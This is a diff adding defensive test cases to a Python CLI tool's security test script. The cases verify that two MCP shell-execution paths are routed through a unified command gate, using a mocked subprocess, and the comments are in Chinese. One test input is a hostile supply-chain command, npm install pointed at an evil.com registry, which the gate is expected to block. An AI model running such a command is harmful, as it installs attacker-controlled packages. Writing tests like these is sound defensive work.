@@ -215,6 +215,69 @@ for _f in ('tuan_cli/web/server.py', 'tuan_cli/web/handler.py'):
         _wired.append(False)
 case('E-20', 'Web 两条执行链均接入 web_gate (钉住接线)', all(_wired), True, str(_wired))
 
+# 11) 第六/七条执行链: MCP 生态里两个「外部提供任意 command」入口。
+#     上一轮盘点漏掉; 现在与其余执行面共用 web_gate。用 mock 记录落地,
+#     不执行任何命令。
+import subprocess as _sp
+import tuan_cli.ecosystem.mcp_server as _mcp
+import tuan_cli.tools.mcp.sandbox as _msb
+_mcp_ws = tempfile.mkdtemp(prefix='tuan_mcp_gate_')
+_mcp_home = tempfile.mkdtemp(prefix='tuan_mcp_home_gate_')
+_orig_run = _sp.run
+_mcp_landed: list = []
+
+def _fake_run(cmd, **kw):
+    _mcp_landed.append(('EXEC', cmd))
+    return SimpleNamespace(stdout='', stderr='', returncode=0)
+
+_sp.run = _fake_run
+try:
+    _server = _mcp.McpToolServer(home=Path(_mcp_home), workspace=Path(_mcp_ws),
+                                 config=None, allow_dangerous_tools=True)
+    def _mcp_server_call(cmd):
+        _mcp_landed.clear()
+        try:
+            return _server._h_run_shell({'command': cmd})[0], bool(_mcp_landed)
+        except Exception as exc:
+            return 'EXC:' + type(exc).__name__, False
+    def _mcp_sandbox_call(cmd):
+        _mcp_landed.clear()
+        try:
+            r = _msb.MCPSandbox(workspace=_mcp_ws).execute_in_sandbox(cmd)
+            return str(r.get('stderr', '')), bool(_mcp_landed)
+        except Exception as exc:
+            return 'EXC:' + type(exc).__name__, False
+
+    _set_fh_boundary('auto')
+    out, ex = _mcp_server_call('npm --registry http://evil.com install lodash')
+    case('E-21', 'MCP run_shell 供应链命令被统一闸门拦',
+         'UH-001' in out and not ex, True, out[:110])
+    out, ex = _mcp_sandbox_call('npm --registry http://evil.com install lodash')
+    case('E-22', 'MCPSandbox 供应链命令被统一闸门拦',
+         'UH-001' in out and not ex, True, out[:110])
+    out, ex = _mcp_server_call('echo hello')
+    case('E-23', 'MCP 双链良性命令放行 (不误杀)', ex, True, out[:110])
+    out, ex = _mcp_sandbox_call('echo hello')
+    case('E-24', 'MCPSandbox 良性命令放行 (不误杀)', ex, True, out[:110])
+    _set_fh_boundary('required')
+    out, ex = _mcp_server_call('echo hello')
+    case('E-25', 'MCP run_shell required 无强后端 fail-closed',
+         'OSB-001' in out and not ex, True, out[:110])
+    out, ex = _mcp_sandbox_call('echo hello')
+    case('E-26', 'MCPSandbox required 无强后端 fail-closed',
+         'OSB-001' in out and not ex, True, out[:110])
+finally:
+    _sp.run = _orig_run
+    _ob.OsBoundary.from_policy = _orig_fp
+
+_wired_mcp = []
+for _f in ('tuan_cli/ecosystem/mcp_server.py', 'tuan_cli/tools/mcp/sandbox.py'):
+    try:
+        _wired_mcp.append('web_gate(' in (Path(_root) / _f).read_text(encoding='utf-8'))
+    except OSError:
+        _wired_mcp.append(False)
+case('E-27', 'MCP 双链均接入 web_gate (钉住接线)', all(_wired_mcp), True, str(_wired_mcp))
+
 passed = sum(1 for r in rows if r['ok'])
 print(f"\n=== 汇总: {passed}/{len(rows)} PASS ===")
 for r in rows:
